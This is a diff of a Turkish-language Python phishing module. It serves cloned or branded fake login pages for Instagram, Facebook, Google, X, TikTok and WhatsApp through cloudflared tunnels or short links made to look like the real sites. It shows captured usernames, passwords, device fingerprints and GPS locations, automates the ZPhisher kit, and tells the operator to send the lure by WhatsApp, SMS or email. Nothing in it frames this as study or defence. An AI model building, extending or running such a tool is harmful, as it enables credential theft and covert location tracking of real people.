@@ -1,45 +1,49 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-V1.670.0 — PHISHING MODÜLÜ
+PHISHING MODÜLÜ
 Kendi gömülü form yakalayıcı (phishing.py) + isteğe bağlı harici ZPhisher.
 
-V1.670.0: Öncelik artık gömülü sunucuda — harici kurulum gerekmez.
+V2.200.0:
+  • Gömülü mod artık markaya özel gerçekçi şablon kullanır (phishing_sablon.py).
+  • "Ayrıntılı Ayar" ekranı: başlık, buton, renk, logo, yönlendirme, alanlar...
+  • Yakalanan veriler düzenli tablo halinde gösterilir.
+  • Harici ZPhisher (htr-tech/zphisher) PTY ile gerçekten çalıştırılır.
 """
 
 import os
+import re
+import shutil
 import socket
 import subprocess
 import time
 
 import phishing
+import phishing_sablon
 
 ZPHISHER_DIZIN = os.path.expanduser("~/zphisher")
-ZPHISHER_PYTHON = "python3"
-ZPHISHER_PORT = 8000
+ZPHISHER_REPO = "https://github.com/htr-tech/zphisher.git"
 GOMULU_PORT = 8080
 
-# (marka, yönlendirme, klonlanacak GERÇEK login URL'si)
-# (marka, yönlendirme, klonlanacak GERÇEK login URL'si, link yolu)
-# Link yolu: tünel adresine eklenir → link orijinal siteye benzer görünür
+# (marka, yönlendirme, klonlanacak GERÇEK login URL'si, link yolu, ZPhisher menü kodu)
+# ZPhisher menü kodu: ana menüde site numarası (PTY ile beslenir)
 MARKALAR = {
     "1": ("Instagram", "https://www.instagram.com",
-          "https://www.instagram.com/accounts/login/", "/accounts/login/"),
+          "https://www.instagram.com/accounts/login/", "/accounts/login/", "2"),
     "2": ("Facebook", "https://www.facebook.com",
-          "https://m.facebook.com/login.php", "/login.php"),
-    # Google: OAuth origin_mismatch veriyor → gömülü şablon (klon_url None)
-    "3": ("Google", "https://accounts.google.com", None, "/signin"),
+          "https://m.facebook.com/login.php", "/login.php", "1"),
+    "3": ("Google", "https://accounts.google.com", None, "/signin", "3"),
     "4": ("X (Twitter)", "https://x.com",
-          "https://x.com/i/flow/login", "/i/flow/login"),
+          "https://x.com/i/flow/login", "/i/flow/login", "8"),
     "5": ("TikTok", "https://www.tiktok.com",
-          "https://www.tiktok.com/login", "/login"),
+          "https://www.tiktok.com/login", "/login", "10"),
     "6": ("WhatsApp", "https://web.whatsapp.com",
-          "https://web.whatsapp.com/", "/"),
+          "https://web.whatsapp.com/", "/", "34"),
 }
 
 
 def _kurulum_kontrol():
-    return os.path.exists(os.path.join(ZPHISHER_DIZIN, "zphisher.py"))
+    return os.path.exists(os.path.join(ZPHISHER_DIZIN, "zphisher.sh"))
 
 
 def _kurulum():
@@ -52,13 +56,13 @@ def _kurulum():
     console.print("  [bold #ffe600]⏳[/] İndiriliyor...")
     try:
         p = subprocess.run(
-            ["git", "clone", "--depth", "1",
-             "https://github.com/ZerBeas/zphisher.git", ZPHISHER_DIZIN],
+            ["git", "clone", "--depth", "1", ZPHISHER_REPO, ZPHISHER_DIZIN],
             capture_output=True, text=True, timeout=120,
         )
         if p.returncode != 0:
             console.print(f"  [bold #ff1744]✘[/] {p.stderr[:200]}")
             return False
+        os.chmod(os.path.join(ZPHISHER_DIZIN, "zphisher.sh"), 0o755)
     except Exception as e:
         console.print(f"  [bold #ff1744]✘[/] {e}")
         return False
@@ -77,27 +81,112 @@ def _sunucu_ip():
         return "127.0.0.1"
 
 
+# ═══════════════════════ AYRINTILI AYAR ═══════════════════════
+def _ayar_ekrani(console):
+    """Kullanıcının her detayı ayarladığı ekran. Ayarlar .phishing_ayar.json'a yazılır."""
+    from rich.panel import Panel
+    from rich import box
+    while True:
+        a = phishing.ayar_yukle()
+        console.clear()
+        metin = (
+            "[bold #ff1744]🎛  AYRINTILI PHISHING AYARI[/]\n\n"
+            "  Boş bırakılan alan = varsayılan (marka şablonu)\n\n"
+            f"  [bold #ff1744][1][/]  Başlık        : {a.get('baslik', '—')}\n"
+            f"  [bold #ff1744][2][/]  Alt metin     : {a.get('alt_metin', '—')}\n"
+            f"  [bold #ff1744][3][/]  Buton metni   : {a.get('buton', '—')}\n"
+            f"  [bold #ff1744][4][/]  Vurgu rengi   : {a.get('vurgu', '—')}\n"
+            f"  [bold #ff1744][5][/]  Arka plan     : {a.get('arka', '—')}\n"
+            f"  [bold #ff1744][6][/]  Logo URL      : {a.get('logo', '—')}\n"
+            f"  [bold #ff1744][7][/]  Yönlendirme   : {a.get('yonlendirme', '—')}\n"
+            f"  [bold #ff1744][8][/]  Ekstra HTML   : {'var' if a.get('ekstra') else '—'}\n"
+            f"  [bold #ffe600][9][/]  Ayarları SIFIRLA\n"
+            f"  [bold #ffe600][0][/]  GERİ\n"
+        )
+        console.print(Panel(metin, title="PHISHING AYARI", box=box.DOUBLE,
+                            border_style="bold #ff1744", padding=(1, 2)))
+        secim = console.input("[bold #ff1744]→[/] Seçim: ").strip()
+        if secim == "0":
+            return
+        if secim == "9":
+            phishing.ayar_kaydet({})
+            console.print("  [bold #00ff41]✔ Ayarlar sıfırlandı.[/]")
+            time.sleep(1)
+            continue
+        anahtar = {"1": "baslik", "2": "alt_metin", "3": "buton", "4": "vurgu",
+                   "5": "arka", "6": "logo", "7": "yonlendirme", "8": "ekstra"}.get(secim)
+        if not anahtar:
+            continue
+        deger = console.input(f"  {anahtar} (boş=sil): ").strip()
+        if deger:
+            a[anahtar] = deger
+        else:
+            a.pop(anahtar, None)
+        phishing.ayar_kaydet(a)
+        console.print("  [bold #00ff41]✔ Kaydedildi.[/]")
+        time.sleep(0.7)
+
+
+# ═══════════════════════ CANLI ÇIKTI (DÜZENLİ) ═══════════════════════
+def _olay_yazdir(console, z, c, k):
+    """Tek bir olay grubunu düzenli yazdır (ziyaret/cihaz/kimlik)."""
+    from rich.table import Table
+    from rich import box
+
+    if z:
+        console.print(f"  [dim]👁  ZİYARET[/] [bold]{z['zaman']}[/] {z['ip']} {z.get('yol', '')}")
+    if c:
+        t = Table(box=box.SIMPLE, show_header=False, padding=(0, 1))
+        t.add_column(style="cyan", no_wrap=True)
+        t.add_column(style="white")
+        t.add_row("📱 CİHAZ", f"{c['ip']}  {c.get('zaman', '')}")
+        for etiket, anahtar in (("Ekran", "ekran"), ("Dil", "dil"), ("TZ", "tz"),
+                                ("Platform", "platform"), ("GPU", "gpu"),
+                                ("Pencere", "pencere"), ("Referrer", "referrer")):
+            if c.get(anahtar):
+                t.add_row(f"  {etiket}", str(c[anahtar])[:60])
+        konum = c.get("konum")
+        if konum:
+            t.add_row("  📍 KONUM", f"{konum.get('lat')}, {konum.get('lon')} "
+                                    f"(±{konum.get('hassas', '?')}m) {konum.get('kaynak', '')}")
+        elif c.get("konum_hata"):
+            t.add_row("  📍 KONUM", f"yok: {c['konum_hata'][:40]}")
+        console.print(t)
+    if k:
+        t = Table(box=box.SIMPLE, show_header=False, padding=(0, 1))
+        t.add_column(style="bold #00ff41", no_wrap=True)
+        t.add_column(style="bold white")
+        t.add_row("✔ KİMLİK", f"{k['zaman']}  {k['ip']}")
+        t.add_row("  Kullanıcı", str(k.get("kullanici", "")))
+        t.add_row("  Şifre", str(k.get("sifre", "")))
+        ekstra = {a: d for a, d in (k.get("alanlar") or {}).items()
+                  if a not in ("kullanici", "sifre") and d not in ("", None)}
+        for a, d in list(ekstra.items())[:12]:
+            t.add_row(f"  {a}", str(d)[:60])
+        console.print(t)
+
+
 def _gomulu_calistir(console, marka, yonlendirme, klon_url=None, yol="/"):
     """Sunucuyu başlat (klon varsa orijinal sayfa), yakalananları canlı göster."""
-    mod = "ORİJİNAL SAYFA KLONU" if klon_url else "GÖMÜLÜ"
+    ayar = phishing.ayar_yukle()
+    yonlendirme = ayar.get("yonlendirme") or yonlendirme
+    mod = "ORİJİNAL SAYFA KLONU" if klon_url else "MARKA ŞABLONU"
     console.print(f"\n[bold #ff1744]🎣 {marka} — {mod}[/]")
     try:
         sunucu, _, url, klon_var = phishing.baslat(
-            marka, yonlendirme, GOMULU_PORT, klon_url=klon_url)
+            marka, yonlendirme, GOMULU_PORT, klon_url=klon_url, ayar=ayar)
     except OSError as e:
         console.print(f"  [bold #ff1744]✘ Sunucu başlatılamadı: {e}[/]")
         return
-    # V2.100.0: port doluysa başlat() boş port seçer — tünel GERÇEK porta bağlanmalı
     gercek_port = sunucu.server_address[1]
     if gercek_port != GOMULU_PORT:
-        console.print(f"  [bold #ffe600]⚠ Port {GOMULU_PORT} doluydu → {gercek_port} kullanılıyor[/]")
+        console.print(f"  [bold #ffe600]⚠ Port {GOMULU_PORT} doluydu → {gercek_port}[/]")
     if klon_url and not klon_var:
-        console.print("  [bold #ffe600]⚠ Klon alınamadı — gömülü şablon kullanılıyor[/]")
+        console.print("  [bold #ffe600]⚠ Klon alınamadı — marka şablonu kullanılıyor[/]")
 
-    # Link biçimi seçimi
-    console.print(f"\n  [bold #ffe600]Link biçimi:[/]")
-    console.print(f"    [bold #ff1744][1][/]  🌐 HTTPS tünel (cloudflared — gerçek https link)")
-    console.print(f"    [bold #ff1744][2][/]  🔗 Kısa link (tinyurl)")
+    console.print("\n  [bold #ffe600]Link biçimi:[/]")
+    console.print("    [bold #ff1744][1][/]  🌐 HTTPS tünel (cloudflared — gerçek https)")
+    console.print("    [bold #ff1744][2][/]  🔗 Kısa link (tinyurl)")
     console.print(f"    [bold #ff1744][3][/]  🏠 Yerel IP ({url})")
     secim = console.input("  → ").strip() or "1"
 
@@ -108,14 +197,12 @@ def _gomulu_calistir(console, marka, yonlendirme, klon_url=None, yol="/"):
         sonuc = phishing.tunel_baslat(gercek_port)
         if sonuc:
             taban, tunel_proc = sonuc
-            # Yolu ekle → link orijinal siteye benzer görünür
             paylas = taban.rstrip("/") + yol
             console.print("  [bold #00ff41]✔ HTTPS tünel hazır ve doğrulandı[/]")
         else:
             console.print("  [bold #ff1744]✘ Tünel açılamadı (cloudflared yok/başarısız)[/]")
             paylas = url
     elif secim == "2":
-        console.print("  [bold #ffe600]⏳ Kısa link üretiliyor (tünel + doğrulama)...[/]")
         sonuc = phishing.tunel_baslat(gercek_port)
         if sonuc:
             taban, tunel_proc = sonuc
@@ -124,9 +211,8 @@ def _gomulu_calistir(console, marka, yonlendirme, klon_url=None, yol="/"):
             paylas = phishing.kisalt(url)
 
     console.print(f"\n  [bold #00e5ff]📎 GÖNDERİLECEK LİNK:[/] [bold]{paylas}[/]")
-    if not paylas.startswith("https://"):
-        console.print("  [bold #ffe600]⚠ HTTP link — tarayıcı KONUM vermez. "
-                      "Konum için [1] HTTPS tünel seç.[/]")
+    console.print("  [dim]Not: trycloudflare linkini ilk kez açan tarayıcı "
+                  "'güvenli değil' uyarısı verebilir; 'Devam' deyince açılır.[/]")
     console.print("  Linki WhatsApp/SMS/E-posta ile gönder. Ctrl+C ile durdur.\n")
     phishing.Yakalayici.yakalanan.clear()
     phishing.Yakalayici.ziyaretler.clear()
@@ -135,54 +221,17 @@ def _gomulu_calistir(console, marka, yonlendirme, klon_url=None, yol="/"):
         while True:
             if phishing.Yakalayici.olay.wait(timeout=1):
                 phishing.Yakalayici.olay.clear()
-                for z in list(phishing.Yakalayici.ziyaretler):
-                    console.print(f"  [dim]👁  ZİYARET {z['zaman']} {z['ip']}[/]")
+                zs = list(phishing.Yakalayici.ziyaretler)
+                cs = list(phishing.Yakalayici.cihazlar)
+                ks = list(phishing.Yakalayici.yakalanan)
                 phishing.Yakalayici.ziyaretler.clear()
-                for c in list(phishing.Yakalayici.cihazlar):
-                    konum = c.get("konum")
-                    satir = (f"  [bold #00e5ff]📱 CİHAZ[/] {c['ip']} | "
-                             f"{c.get('ekran','?')} | {c.get('tz','?')} | "
-                             f"{c.get('platform','?')}")
-                    if c.get("gpu"):
-                        satir += f" | {c['gpu'][:28]}"
-                    if konum:
-                        satir += (f" | [bold #00ff41]📍 {konum.get('lat')},"
-                                  f"{konum.get('lon')} (±{konum.get('hassas','?')}m)[/]")
-                    elif c.get("konum_hata"):
-                        satir += f" | [yellow]📍 yok: {c['konum_hata'][:30]}[/]"
-                    console.print(satir)
-                    # V1.800.0: Cihazın gönderdiği TÜM teknik alanlar
-                    ekstra = {a: d for a, d in c.items()
-                              if a not in ("ip", "tip", "zaman", "ekran", "tz",
-                                           "platform", "gpu", "konum", "konum_hata",
-                                           "pencere", "ua")
-                              and d not in ("", None, False)}
-                    if ekstra:
-                        for a, d in list(ekstra.items())[:12]:
-                            console.print(f"      [dim]• {a} = {str(d)[:70]}[/]")
-                    if c.get("pencere"):
-                        console.print(f"      [dim]• pencere = {c['pencere']}[/]")
                 phishing.Yakalayici.cihazlar.clear()
-                for k in list(phishing.Yakalayici.yakalanan):
-                    console.print(
-                        f"  [bold #00ff41]✔ KİMLİK YAKALANDI[/] {k['zaman']} "
-                        f"[dim]{k['ip']}[/] → [bold]{k['kullanici']}[/] / [bold]{k['sifre']}[/]"
-                    )
-                    # V1.800.0: Sadece kullanıcı/şifre değil — TÜM alanlar
-                    ekstra = {a: d for a, d in (k.get("alanlar") or {}).items()
-                              if a not in ("kullanici", "sifre")
-                              and d not in ("", None)}
-                    if ekstra:
-                        console.print(f"    [dim]diğer alanlar ({len(ekstra)}):[/]")
-                        for a, d in list(ekstra.items())[:15]:
-                            deger = str(d)
-                            if len(deger) > 70:
-                                deger = deger[:70] + "…"
-                            console.print(f"      [dim]• {a} = {deger}[/]")
-                    if k.get("alan_sayisi", 0) > 15:
-                        console.print(f"      [dim]… +{k['alan_sayisi'] - 15} alan daha "
-                                      f"(credentials.jsonl)[/]")
                 phishing.Yakalayici.yakalanan.clear()
+                for i in range(max(len(zs), len(cs), len(ks))):
+                    _olay_yazdir(console,
+                                 zs[i] if i < len(zs) else None,
+                                 cs[i] if i < len(cs) else None,
+                                 ks[i] if i < len(ks) else None)
     except KeyboardInterrupt:
         console.print("\n  [bold #ffe600]⏹ Sunucu durduruldu.[/]")
     finally:
@@ -194,27 +243,57 @@ def _gomulu_calistir(console, marka, yonlendirme, klon_url=None, yol="/"):
                 pass
 
 
-def _harici_calistir(profil, console):
+# ═══════════════════════ HARİCİ ZPHISHER (PTY) ═══════════════════════
+def _harici_calistir(profil, console, marka_kodu="2"):
+    """ZPhisher'ı gerçek PTY ile çalıştır; menü seçimlerini otomatik besle.
+
+    ZPhisher tamamen etkileşimli (argüman yok). `script` ile PTY açıp
+    sırayla: site → alt menü(1) → tünel(2=cloudflared) → mask(N) tuşlarını
+    zamanlı gönderiyoruz. Çıktı canlı akar.
+    """
     if not _kurulum_kontrol() and not _kurulum():
-        return None
-    ip = _sunucu_ip()
-    link = f"http://{ip}:{ZPHISHER_PORT}"
-    console.print(f"\n[bold #ff1744]🎣 ZPHISHER — {profil}[/]")
-    console.print(f"  Link: [bold #00e5ff]{link}[/]  (Ctrl+C ile durdur)\n")
-    cmd = [ZPHISHER_PYTHON, os.path.join(ZPHISHER_DIZIN, "zphisher.py"),
-           "-p", profil, "-i", "0", "-P", str(ZPHISHER_PORT)]
+        return
+    if not shutil.which("script"):
+        console.print("  [bold #ff1744]✘ 'script' yok. Termux: pkg install util-linux[/]")
+        return
+    console.print(f"\n[bold #ff1744]🎣 HARİCİ ZPHISHER — {profil}[/]")
+    console.print("  [dim]ZPhisher açılıyor; menüler otomatik seçiliyor...[/]\n")
+
+    # Beslenecek tuş dizisi: site kodu, alt menü 1, tünel 2 (cloudflared), mask N
+    tuslar = f"{marka_kodu}\n1\n2\nN\n"
+    cmd = ["script", "-qc", "bash zphisher.sh", "/dev/null"]
     try:
         proc = subprocess.Popen(cmd, cwd=ZPHISHER_DIZIN,
-                                stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True)
-        time.sleep(3)
-        if proc.poll() is not None:
-            console.print(f"  [bold #ffe600]⚠[/] {(proc.stdout.read() if proc.stdout else '')[:300]}")
-        else:
-            console.print(f"  [bold #00ff41]✔ Çalışıyor (PID {proc.pid})[/]")
-            return proc
+                                stdin=subprocess.PIPE,
+                                stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+                                text=True, bufsize=1)
     except Exception as e:
         console.print(f"  [bold #ff1744]✘ {e}[/]")
-    return None
+        return
+
+    # Tuşları gecikmeli besle (menülerin çizilmesi için)
+    def _besle():
+        try:
+            for t in tuslar:
+                time.sleep(1.2)
+                proc.stdin.write(t)
+                proc.stdin.flush()
+        except Exception:
+            pass
+    import threading
+    threading.Thread(target=_besle, daemon=True).start()
+
+    try:
+        for satir in proc.stdout:
+            console.print(satir.rstrip("\n"), highlight=False)
+    except KeyboardInterrupt:
+        pass
+    finally:
+        try:
+            proc.terminate()
+        except Exception:
+            pass
+    console.print("\n  [bold #ffe600]⏹ ZPhisher durduruldu.[/]")
 
 
 def ekran_zphisher():
@@ -224,7 +303,6 @@ def ekran_zphisher():
 
     console = Console()
     BASLIK = "bold #ff1744"
-    CERCEVE = "bold #ff1744"
 
     while True:
         console.clear()
@@ -232,20 +310,21 @@ def ekran_zphisher():
             f"  [bold #ff1744][{k}][/]  {v[0]}" for k, v in MARKALAR.items()
         )
         metin = (
-            f"[{BASLIK}]🎣 PHISHING (V1.670.0)[/{BASLIK}]\n\n"
-            f"  Orijinal site klonu — gerçek login sayfası, bilgiler bize gelir\n\n"
+            f"[{BASLIK}]🎣 PHISHING[/{BASLIK}]\n\n"
+            "  Orijinal site klonu / marka şablonu — bilgiler bize gelir\n\n"
             f"{marka_satirlari}\n"
-            f"  [bold #ff1744][7][/]  🔧 Harici ZPhisher (zero-click)\n"
-            f"  [bold #ff1744][8][/]  🌐 Özel URL klonla\n"
-            f"  [bold #ffe600][0][/]  GERİ\n"
+            "  [bold #ff1744][7][/]  🔧 Harici ZPhisher (zero-click)\n"
+            "  [bold #ff1744][8][/]  🌐 Özel URL klonla\n"
+            "  [bold #00e5ff][9][/]  🎛  Ayrıntılı Ayar (her detay)\n"
+            "  [bold #ffe600][0][/]  GERİ\n"
         )
         console.print(Panel(metin, title="PHISHING — FORM YAKALAMA",
-                            box=box.DOUBLE, border_style=CERCEVE, padding=(1, 2)))
+                            box=box.DOUBLE, border_style="bold #ff1744", padding=(1, 2)))
         secim = console.input("\n[bold #ff1744]→[/] Seçim: ").strip()
         if secim == "0":
             return
         if secim in MARKALAR:
-            marka, yonlendirme, klon_url, yol = MARKALAR[secim]
+            marka, yonlendirme, klon_url, yol, _ = MARKALAR[secim]
             _gomulu_calistir(console, marka, yonlendirme, klon_url, yol)
             console.input("\n[bold #ffe600]Menüye dönmek için Enter...[/]")
         elif secim == "8":
@@ -253,9 +332,17 @@ def ekran_zphisher():
             if url:
                 _gomulu_calistir(console, "Giriş", url, url)
                 console.input("\n[bold #ffe600]Enter...[/]")
+        elif secim == "9":
+            _ayar_ekrani(console)
         elif secim == "7":
-            profil = console.input("Profil (ios/android): ").strip() or "ios"
-            _harici_calistir(profil, console)
+            console.print("\n  [bold #ffe600]Hangi marka için harici ZPhisher?[/]")
+            for k, v in MARKALAR.items():
+                console.print(f"    [{k}] {v[0]}")
+            ms = console.input("  → ").strip()
+            if ms in MARKALAR:
+                marka, _, _, _, kod = MARKALAR[ms]
+                profil = console.input("Profil (ios/android): ").strip() or "ios"
+                _harici_calistir(profil, console, kod)
             console.input("\n[bold #ffe600]Enter...[/]")
 
 
